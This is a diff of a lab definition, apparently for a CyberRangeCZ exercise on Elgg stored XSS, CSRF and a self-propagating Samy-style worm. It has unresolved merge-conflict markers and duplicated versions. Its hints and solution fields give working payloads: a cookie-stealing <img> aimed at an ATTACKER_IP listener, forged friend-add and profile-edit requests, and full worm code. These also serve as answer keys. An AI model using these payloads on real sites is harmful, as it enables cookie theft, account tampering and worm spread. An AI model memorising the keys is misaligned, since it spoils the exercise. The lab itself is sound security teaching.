@@ -46,6 +46,7 @@
       "hints": [
         {
           "title": "Find the injection point",
+<<<<<<< HEAD
           "content": "Look for the profile field that accepts HTML when Text/HTML mode is selected (About Me / description).",
           "hint_penalty": 0.25,
           "order": 0
@@ -61,6 +62,17 @@
           "content": "The flag is released only when `alert()` actually runs in Alice's browser on Samy's profile with a message containing `LAB1_XSS_EXECUTED`.",
           "hint_penalty": 1,
           "order": 2
+=======
+          "content": "The profile field that accepts HTML when Text/HTML mode is selected (About Me / description) is where the script goes.",
+          "hint_penalty": 0.5,
+          "order": 0
+        },
+        {
+          "title": "Fire it in the victim's browser",
+          "content": "Your script must run in Alice's browser when she opens Samy's profile, not just while you edit Samy. The flag is released only when alert() actually fires there with a message containing LAB1_XSS_EXECUTED.",
+          "hint_penalty": 1,
+          "order": 1
+>>>>>>> d646371 (v2)
         }
       ],
       "incorrect_answer_limit": 10,
@@ -85,6 +97,7 @@
       "solution_penalized": true,
       "hints": [
         {
+<<<<<<< HEAD
           "title": "Listener location",
           "content": "The listener runs on the **attacker** VM, not on the web server. Think about which netcat options let it stay listening after a connection.",
           "hint_penalty": 0.25,
@@ -101,6 +114,18 @@
           "content": "An image tag can trigger a cross-origin GET request without needing CORS. The browser fetches the URL when the profile is rendered — you need to build the URL at view time, not at save time.",
           "hint_penalty": 1,
           "order": 2
+=======
+          "title": "Set up the listener",
+          "content": "The listener runs on the attacker VM: use a netcat option that keeps it listening after a connection. The victim must be able to reach it, so use the attacker's IP on the interface that reaches the web server.",
+          "hint_penalty": 0.5,
+          "order": 0
+        },
+        {
+          "title": "Exfiltrate at view time",
+          "content": "Inject an <img> whose URL is built when the page renders and contains escape(document.cookie), pointing at http://<ATTACKER_IP>:5555/. The browser fetches it as Alice views the profile, sending her cookie to your listener.",
+          "hint_penalty": 1,
+          "order": 1
+>>>>>>> d646371 (v2)
         }
       ],
       "incorrect_answer_limit": 10,
@@ -119,6 +144,7 @@
       "minimal_possible_solve_time": null,
       "answer": null,
       "answer_variable_name": "task4_flag",
+<<<<<<< HEAD
       "content": "## Objective\n\nMake the victim's browser issue the same request Elgg normally sends when a user adds a friend, so that Samy is added to Alice's friends without her choosing to.\n\n## What to do\n\n1. Log in as `alice` and open Firefox DevTools (**F12**) → **Network**.\n2. Add any user as a friend by hand and watch the request Elgg sends. Note the URL, the target user's GUID, and Elgg's security parameters.\n3. Those security parameters are also available to page scripts, so your injected code can read the current values at view time.\n4. From Samy's stored XSS, forge that same request from Alice's browser, targeting Samy's GUID.\n5. Open Alice's **Friends** page and confirm Samy is listed.\n\n## Submit\n\nThe Task 3 verification value shown on the page once Samy is in Alice's friends. If it does not appear immediately, refresh the page.\n\nCyberRangeCZ controls access to the next task; no custom server-side progression endpoint is used.",
       "max_score": 3,
       "solution": "Payload to store in Samy's About field (fill `<SAMY_GUID>`):\n\n```html\n<script>\nfetch('/action/friends/add?friend=<SAMY_GUID>&__elgg_ts=' + elgg.security.token.__elgg_ts +\n      '&__elgg_token=' + elgg.security.token.__elgg_token,\n      { credentials: 'same-origin' });\n</script>\n```\n\n- `<SAMY_GUID>` → Samy's user GUID. Get it by adding Samy as a friend by hand while logged in as Alice and reading the `friend=` parameter from the captured request.\n- The tokens are read live from `elgg.security.token.*` at view time, so they do not need to be copied from Network.\n\nHard-coded token variant (replace the two token reads with literal values from the capture):\n\n```html\n<script>\nfetch('/action/friends/add?friend=<SAMY_GUID>&__elgg_ts=<ELGG_TS>&__elgg_token=<ELGG_TOKEN>', { credentials: 'same-origin' });\n</script>\n```\n\nHard-coded tokens must be current for Alice's session or the request returns `403`.",
@@ -147,6 +173,24 @@
           "content": "After Alice views Samy's profile, open Alice's Friends page. If Samy is not listed, check the Network tab for the forged request — a `403` means the token or session is wrong.",
           "hint_penalty": 1,
           "order": 3
+=======
+      "content": "## Objective\n\nMake the victim's browser issue the same request Elgg normally sends when a user adds a friend, so that Samy is added to Alice's friends without her choosing to.\n\n## What to do\n\n1. Log in as `alice` and open Firefox DevTools (**F12**) → **Network**.\n2. Add any user as a friend by hand and watch the request Elgg sends. Note the URL, the target user's GUID, and Elgg's security parameters.\n3. Those security parameters are also available to page scripts, so your injected code can read the current values at view time.\n4. From Samy's stored XSS, forge that same request from Alice's browser, targeting Samy's GUID.\n5. Open Alice's **Friends** page and confirm Samy is listed.\n\n## Tips\n\n- **Use Elgg's security tokens.** This is a state-changing request, so it must carry `__elgg_ts` and `__elgg_token`. Read them live from `elgg.security.token` inside your script: they match the current viewer's session, while values copied by hand expire and come back as `403`.\n- **If nothing happens, start the script a little later.** A script stored in a profile can run before Elgg's own JavaScript has loaded, so `elgg` is not defined yet and the code fails silently. Make it wait and retry: check for `window.elgg`, and if it is not ready call the function again after a short delay (for example with `setTimeout`) until it is, then send the request.\n\n## Submit\n\nThe Task 3 verification value shown on the page once Samy is in Alice's friends. If it does not appear immediately, refresh the page.\n\nCyberRangeCZ controls access to the next task; no custom server-side progression endpoint is used.",
+      "max_score": 3,
+      "solution": "Payload to store in Samy's About field (fill `<SAMY_GUID>`). The script waits for Elgg to finish loading, then reads the tokens live:\n\n```html\n<script>\n(function wait(n){\n  if (window.elgg && elgg.security && elgg.security.token) {\n    var t = elgg.security.token;\n    fetch('/action/friends/add?friend=<SAMY_GUID>&__elgg_ts=' + t.__elgg_ts +\n          '&__elgg_token=' + t.__elgg_token,\n          { credentials: 'same-origin' });\n  } else if (n < 100) {\n    setTimeout(function(){ wait(n + 1); }, 100);\n  }\n})(0);\n</script>\n```\n\n- `<SAMY_GUID>` -> Samy's user GUID. Add Samy as a friend by hand while logged in as Alice and read the `friend=` parameter from the captured request.\n- The `wait()` wrapper matters: a stored inline script can run before Elgg's JavaScript is ready, so `elgg.security.token` is read only once `elgg` exists. The tokens are read live at view time, never copied from the Network tab.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Observe a real friend-add",
+          "content": "With DevTools -> Network open, add a friend by hand as Alice. Note the URL and the friend= parameter (the target GUID); it varies per sandbox, so read it from your own capture.",
+          "hint_penalty": 0.5,
+          "order": 0
+        },
+        {
+          "title": "Forge it from the stored script",
+          "content": "From Samy's XSS call fetch('/action/friends/add?friend=<SAMY_GUID>...') with Elgg's __elgg_ts and __elgg_token read live from elgg.security.token. Wrap the script so it waits until elgg is defined before firing, because a stored inline script can run before Elgg's JS has loaded.",
+          "hint_penalty": 1,
+          "order": 1
+>>>>>>> d646371 (v2)
         }
       ],
       "incorrect_answer_limit": 10,
@@ -165,6 +209,7 @@
       "minimal_possible_solve_time": null,
       "answer": null,
       "answer_variable_name": "task5_flag",
+<<<<<<< HEAD
       "content": "## Objective\n\nForge a profile-update request from the victim's browser, so your script changes Alice's own profile.\n\n## What to do\n\n1. As `alice`, with DevTools → **Network** open, edit your own profile once and inspect the **POST** to `.../action/profile/edit`. Note its parameters: the display name, the About Me field and its matching access level, the profile owner GUID, and Elgg's security parameters.\n2. From Samy's stored XSS, build an Ajax **POST** (`XMLHttpRequest` with `Content-Type: application/x-www-form-urlencoded`) that reproduces that request against Alice's account.\n3. Set Alice's **About Me** so that it contains the exact marker `LAB5_PROFILE_UPDATED`.\n4. Send the request with the page's current tokens, then reload Alice's profile to confirm the marker is there.\n\n## Submit\n\nThe Task 4 verification value shown once Alice's profile contains the marker.\n\nCyberRangeCZ controls access to the next task; no custom server-side progression endpoint is used.",
       "max_score": 3,
       "solution": "Payload to store in Samy's About field (fill `<ALICE_GUID>`; tokens are read live):\n\n```html\n<script>\n(function(){\n  var body = '__elgg_token=' + encodeURIComponent(elgg.security.token.__elgg_token)\n           + '&__elgg_ts=' + encodeURIComponent(elgg.security.token.__elgg_ts)\n           + '&guid=<ALICE_GUID>'\n           + '&name=Alice'\n           + '&description=LAB5_PROFILE_UPDATED'\n           + '&accesslevel%5Bdescription%5D=2'\n           + '&briefdescription=&accesslevel%5Bbriefdescription%5D=2'\n           + '&location=&accesslevel%5Blocation%5D=2'\n           + '&interests=&accesslevel%5Binterests%5D=2'\n           + '&skills=&accesslevel%5Bskills%5D=2'\n           + '&contactemail=&accesslevel%5Bcontactemail%5D=2'\n           + '&phone=&accesslevel%5Bphone%5D=2'\n           + '&mobile=&accesslevel%5Bmobile%5D=2'\n           + '&website=&accesslevel%5Bwebsite%5D=2'\n           + '&twitter=&accesslevel%5Btwitter%5D=2';\n\n  var xhr = new XMLHttpRequest();\n  xhr.open('POST', '/action/profile/edit', true);\n  xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');\n  xhr.withCredentials = true;\n  xhr.send(body);\n})();\n</script>\n```\n\n- `<ALICE_GUID>` → Alice's user GUID. Capture a real profile-edit POST as Alice and read the `guid` field.\n\nHard-coded token variant: replace the two `encodeURIComponent(elgg.security.token.*)` expressions with `<ELGG_TOKEN>` and `<ELGG_TS>` from your capture. Hard-coded tokens must be current for Alice's session or the request returns `403`.",
@@ -193,6 +238,24 @@
           "content": "The description must contain `LAB5_PROFILE_UPDATED`, and the matching access-level entry should be public so the checker can see the marker.",
           "hint_penalty": 1,
           "order": 3
+=======
+      "content": "## Objective\n\nForge a profile-update request from the victim's browser, so your script changes Alice's own profile.\n\n## What to do\n\n1. As `alice`, with DevTools → **Network** open, edit your own profile once and inspect the **POST** to `.../action/profile/edit`. Note its parameters: the display name, the About Me field and its matching access level, the profile owner GUID, and Elgg's security parameters.\n2. From Samy's stored XSS, build an Ajax **POST** (`XMLHttpRequest` with `Content-Type: application/x-www-form-urlencoded`) that reproduces that request against Alice's account.\n3. Set Alice's **About Me** so that it contains the exact marker `LAB5_PROFILE_UPDATED`.\n4. Send the request with the page's current tokens, then reload Alice's profile to confirm the marker is there.\n\n## Tips\n\n- **Use Elgg's security tokens.** This is a state-changing request, so it must carry `__elgg_ts` and `__elgg_token`. Read them live from `elgg.security.token` inside your script: they match the current viewer's session, while values copied by hand expire and come back as `403`.\n- **If nothing happens, start the script a little later.** A script stored in a profile can run before Elgg's own JavaScript has loaded, so `elgg` is not defined yet and the code fails silently. Make it wait and retry: check for `window.elgg`, and if it is not ready call the function again after a short delay (for example with `setTimeout`) until it is, then send the request.\n\n## Submit\n\nThe Task 4 verification value shown once Alice's profile contains the marker.\n\nCyberRangeCZ controls access to the next task; no custom server-side progression endpoint is used.",
+      "max_score": 3,
+      "solution": "Payload to store in Samy's About field (fill `<ALICE_GUID>`). It waits for Elgg, then posts the profile edit with the live tokens:\n\n```html\n<script>\n(function wait(n){\n  if (window.elgg && elgg.security && elgg.security.token) {\n    var t = elgg.security.token;\n    var body = '__elgg_token=' + encodeURIComponent(t.__elgg_token)\n             + '&__elgg_ts=' + encodeURIComponent(t.__elgg_ts)\n             + '&guid=<ALICE_GUID>'\n             + '&name=Alice'\n             + '&description=LAB5_PROFILE_UPDATED'\n             + '&accesslevel%5Bdescription%5D=2'\n             + '&briefdescription=&accesslevel%5Bbriefdescription%5D=2'\n             + '&location=&accesslevel%5Blocation%5D=2'\n             + '&interests=&accesslevel%5Binterests%5D=2'\n             + '&skills=&accesslevel%5Bskills%5D=2'\n             + '&contactemail=&accesslevel%5Bcontactemail%5D=2'\n             + '&phone=&accesslevel%5Bphone%5D=2'\n             + '&mobile=&accesslevel%5Bmobile%5D=2'\n             + '&website=&accesslevel%5Bwebsite%5D=2'\n             + '&twitter=&accesslevel%5Btwitter%5D=2';\n    var xhr = new XMLHttpRequest();\n    xhr.open('POST', '/action/profile/edit', true);\n    xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');\n    xhr.withCredentials = true;\n    xhr.send(body);\n  } else if (n < 100) {\n    setTimeout(function(){ wait(n + 1); }, 100);\n  }\n})(0);\n</script>\n```\n\n- `<ALICE_GUID>` -> Alice's user GUID. Capture a real profile-edit POST as Alice and read the `guid` field.\n- `accesslevel%5Bdescription%5D=2` keeps the About Me public so the checker can read the marker.\n- The `wait()` wrapper reads `elgg.security.token` only after Elgg has loaded; the tokens are live, not hard-coded.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Capture a real profile edit",
+          "content": "Edit your own profile once as Alice with DevTools -> Network open. Note every field in the POST: the guid, the access-level entries, and Elgg's token and timestamp.",
+          "hint_penalty": 0.5,
+          "order": 0
+        },
+        {
+          "title": "Replay it as the victim",
+          "content": "From Samy's XSS send an XMLHttpRequest POST (application/x-www-form-urlencoded) targeting Alice's guid, with description=LAB5_PROFILE_UPDATED and accesslevel[description]=2, reading the tokens live from elgg.security.token. Wrap it so it runs only after elgg has loaded.",
+          "hint_penalty": 1,
+          "order": 1
+>>>>>>> d646371 (v2)
         }
       ],
       "incorrect_answer_limit": 10,
@@ -211,6 +274,7 @@
       "minimal_possible_solve_time": null,
       "answer": null,
       "answer_variable_name": "task6_flag",
+<<<<<<< HEAD
       "content": "## Objective\n\nTurn the previous attack into a self-propagating worm: when Alice views Samy's infected profile, the code copies itself into Alice's profile, so the next person who views Alice is infected too.\n\n## What to do\n\nUse the **DOM approach** (the worm reads its own code from the page, no external file):\n\n1. Give your injected script an id so it can find itself in the DOM.\n2. Inside the script, read your own source back from the DOM, rebuild the full script element as a string, and URL-encode it before sending.\n3. Keep the Task 4 profile-update POST, but set the victim's **About Me** to the rebuilt worm code plus the marker `LAB6_XSS_WORM`.\n4. When Alice views Samy's profile, the worm runs, writes itself (with the marker) into Alice's profile, and stays functional for the next viewer.\n\n## Submit\n\nThe Task 5 verification value shown once Alice's profile contains a `<script>` and the `LAB6_XSS_WORM` marker.\n\nCyberRangeCZ controls access to the next task; no custom server-side progression endpoint is used.",
       "max_score": 2,
       "solution": "Payload to store in Samy's About field. The target GUID must be the current viewer's GUID, looked up live:\n\n```html\n<script id=\"worm\">\n(function(){\n  var code = document.getElementById('worm').innerHTML;\n  var worm = '<script id=\"worm\">' + code + '</' + 'script>';\n  var payload = worm + '\\nLAB6_XSS_WORM';\n\n  var body = '__elgg_token=' + encodeURIComponent(elgg.security.token.__elgg_token)\n           + '&__elgg_ts=' + encodeURIComponent(elgg.security.token.__elgg_ts)\n           + '&guid=' + elgg.session.user.guid\n           + '&name=' + encodeURIComponent(elgg.session.user.name)\n           + '&description=' + encodeURIComponent(payload)\n           + '&accesslevel%5Bdescription%5D=2';\n\n  var xhr = new XMLHttpRequest();\n  xhr.open('POST', '/action/profile/edit', true);\n  xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');\n  xhr.withCredentials = true;\n  xhr.send(body);\n})();\n</script>\n```\n\n- Target GUID = `elgg.session.user.guid`. Do **not** hard-code Alice's GUID — a hard-coded GUID makes the worm a one-shot CSRF that can only ever rewrite one profile.\n- The `'</' + 'script>'` split is intentional: it stops the browser from closing the outer script early.\n- `LAB6_XSS_WORM` is appended after the rebuilt worm so the checker detects the marker on every infected profile.",
@@ -239,6 +303,24 @@
           "content": "After Alice views Samy's profile, check Alice's profile source for the marker. Then log in as a different user, view Alice's profile, and check that user's profile too — that proves the worm spread.",
           "hint_penalty": 0.5,
           "order": 3
+=======
+      "content": "## Objective\n\nTurn the previous attack into a self-propagating worm: when Alice views Samy's infected profile, the code copies itself into Alice's profile, so the next person who views Alice is infected too.\n\n## What to do\n\nUse the **DOM approach** (the worm reads its own code from the page, no external file):\n\n1. Give your injected script an id so it can find itself in the DOM.\n2. Inside the script, read your own source back from the DOM, rebuild the full script element as a string, and URL-encode it before sending.\n3. Keep the Task 4 profile-update POST, but set the victim's **About Me** to the rebuilt worm code plus the marker `LAB6_XSS_WORM`.\n4. When Alice views Samy's profile, the worm runs, writes itself (with the marker) into Alice's profile, and stays functional for the next viewer.\n\n## Tips\n\n- **Use Elgg's security tokens.** The profile-edit request is state-changing, so it must carry `__elgg_ts` and `__elgg_token`, read live from `elgg.security.token` (values copied by hand expire and return `403`).\n- **If the worm does not run, start it a little later.** A script stored in a profile can run before Elgg's JavaScript has loaded, so `elgg` is not defined yet and nothing happens. Have the worm check for `window.elgg` and retry after a short delay (for example with `setTimeout` or `setInterval`) until Elgg is ready, then fire.\n\n## Submit\n\nThe Task 5 verification value shown once Alice's profile contains a `<script>` and the `LAB6_XSS_WORM` marker.\n\nCyberRangeCZ controls access to the next task; no custom server-side progression endpoint is used.",
+      "max_score": 2,
+      "solution": "Payload to store in Samy's About field. The target is the current viewer, looked up live, and the worm waits for Elgg before firing:\n\n```html\n<script id=\"worm\">\n(function(){\n  function fire(){\n    if (!window.elgg || !elgg.security || !elgg.security.token) return false;\n    var code = document.getElementById('worm').innerHTML;\n    var worm = '<script id=\"worm\">' + code + '</' + 'script>';\n    var payload = worm + '\\nLAB6_XSS_WORM';\n    var body = '__elgg_token=' + encodeURIComponent(elgg.security.token.__elgg_token)\n             + '&__elgg_ts=' + encodeURIComponent(elgg.security.token.__elgg_ts)\n             + '&guid=' + elgg.session.user.guid\n             + '&name=' + encodeURIComponent(elgg.session.user.name)\n             + '&description=' + encodeURIComponent(payload)\n             + '&accesslevel%5Bdescription%5D=2';\n    var xhr = new XMLHttpRequest();\n    xhr.open('POST', '/action/profile/edit', true);\n    xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');\n    xhr.withCredentials = true;\n    xhr.send(body);\n    return true;\n  }\n  if (!fire()) {\n    var n = 0, iv = setInterval(function(){ if (fire() || ++n > 100) clearInterval(iv); }, 100);\n  }\n})();\n</script>\n```\n\n- Target GUID = `elgg.session.user.guid` (the current viewer). Do **not** hard-code Alice's GUID, or the worm becomes a one-shot CSRF that only rewrites one profile.\n- `fire()` returns false until `elgg` is ready; the `setInterval` retries so the worm runs whether or not Elgg has finished loading.\n- The `'</' + 'script>'` split stops the browser from closing the outer script early, and `LAB6_XSS_WORM` is appended so the checker detects the marker on every infected profile.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Make the script copy itself",
+          "content": "Use the DOM approach: give the script id=\"worm\", read its own source with document.getElementById('worm').innerHTML, and rebuild the whole <script> tag. Split '</' + 'script>' so the browser does not close it early.",
+          "hint_penalty": 0.5,
+          "order": 0
+        },
+        {
+          "title": "Propagate to each viewer",
+          "content": "Reuse the Task 4 profile-edit POST, but target the current viewer (elgg.session.user.guid) and set the description to the rebuilt worm code plus the marker LAB6_XSS_WORM, so each person who views an infected profile re-infects their own.",
+          "hint_penalty": 1,
+          "order": 1
+>>>>>>> d646371 (v2)
         }
       ],
       "incorrect_answer_limit": 10,
